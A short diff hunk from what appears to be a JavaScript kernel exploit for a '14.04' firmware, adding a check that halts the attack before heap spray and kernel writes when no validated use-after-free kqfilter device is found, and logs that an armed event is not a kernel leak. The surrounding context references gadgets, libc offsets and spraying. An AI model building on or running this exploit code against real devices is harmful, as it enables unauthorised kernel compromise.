@@ -1288,6 +1288,17 @@ async function attempt(ctx, opts) {
   }
   
 
+  // V42: The 14.04 pipe path can arm EVFILT_READ but has not demonstrated
+  // a vulnerable kqfilter/UAF lifetime. An armed event is NOT a kernel leak.
+  // Stop before spray rather than report repeated anchor misses as progress.
+  if (is1404 && !_kqDevice) {
+    say("[V42-BLOCKED] no validated 14.04 UAF device; pipe EVFILT_READ alone is insufficient");
+    say("[V42-DIAG] /dev/dipsw clone refused; no alternative kqfilter device selected");
+    say("[V42-DIAG] anchor=not-attempted (not 'missed'); no spray, no kernel writes");
+    STATE.retry = false;
+    return false;
+  }
+
   const shot = shooter(gad);
   const hostPage = plus(libc, HOST.page), hostFree = plus(libc, HOST.free);
 
